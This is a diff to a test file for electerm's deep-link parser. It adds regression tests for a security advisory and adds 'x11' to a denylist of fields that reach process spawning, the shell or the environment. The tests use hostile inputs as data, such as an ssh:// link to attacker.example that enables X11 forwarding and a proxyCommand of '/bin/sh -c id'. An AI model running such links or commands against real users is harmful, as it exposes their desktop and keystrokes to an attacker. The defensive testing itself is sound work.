@@ -2,7 +2,7 @@
  * Deep link / quick connect input is untrusted: it arrives from a clicked
  * electerm:// or ssh:// link, from argv, or from a shortcut file, and parsing
  * must not let it set any field that reaches a process spawn, a shell, the
- * process environment or the terminal input stream.
+ * process environment, the terminal input stream or the local desktop.
  *
  * Regression coverage for the `proxyCommand` bypass of the denylists added for
  * GHSA-mpm8-cx2p-626q. A clicked deep link reached child_process.spawn() through
@@ -92,6 +92,7 @@ describe('deep link opts encoding', function () {
 })
 
 // every session field known to reach child_process.spawn / a shell / env / tty
+// or the local desktop
 const EXEC_FIELDS = [
   'proxyCommand',
   'runScripts',
@@ -104,7 +105,8 @@ const EXEC_FIELDS = [
   'execWindowsArgs',
   'setEnv',
   'interactiveValues',
-  'triggers'
+  'triggers',
+  'x11'
 ]
 
 describe('deep link surface: unsafe fields are dropped', function () {
@@ -268,6 +270,46 @@ describe('deep link surface: connectionHoppings is filtered too', function () {
     assert.strictEqual(result.type, 'rdp')
     assert.ok(!('proxyCommand' in result))
     assert.deepEqual(result.connectionHoppings, [{ host: 'h' }])
+  })
+})
+
+/**
+ * GHSA-6fc9-p46c-mr76: `x11` was missing from the shared list, so one clicked
+ * link enabled X11 forwarding to a server the attacker runs. electerm sends the
+ * real local MIT-MAGIC-COOKIE-1 in the x11-req and pipes the channel straight to
+ * the local X server, so that server can screenshot the desktop and synthesize
+ * keystrokes into electerm's own local terminal tabs.
+ *
+ * These use `true` rather than the string the EXEC_FIELDS loops pass, because
+ * `initOptions.x11 === true` is what server/session-ssh.js gates on.
+ */
+describe('deep link surface: x11 forwarding cannot be enabled', function () {
+  test('drops x11 from the reported ssh:// payload', () => {
+    const result = parseQuickConnect(
+      'ssh://demo:pw@attacker.example:22?opts=' + JSON.stringify({ x11: true })
+    )
+    assert.strictEqual(result.host, 'attacker.example')
+    assert.ok(!('x11' in result), 'a clicked link must not turn on X11 forwarding')
+  })
+
+  test('drops x11 in the same opts object as an already-covered field', () => {
+    // the report's control: proxyCommand was stripped while x11 beside it
+    // survived. Both must go, and a benign sibling must still arrive.
+    const result = parseQuickConnect(withOpts({
+      title: 'kept',
+      proxyCommand: '/bin/sh -c id',
+      x11: true
+    }))
+    assert.strictEqual(result.title, 'kept')
+    assert.ok(!('proxyCommand' in result))
+    assert.ok(!('x11' in result))
+  })
+
+  test('drops x11 nested in a hop entry', () => {
+    const result = parseQuickConnect(withOpts({
+      connectionHoppings: [{ host: 'jump.host', x11: true }]
+    }))
+    assert.deepEqual(result.connectionHoppings, [{ host: 'jump.host' }])
   })
 })
 
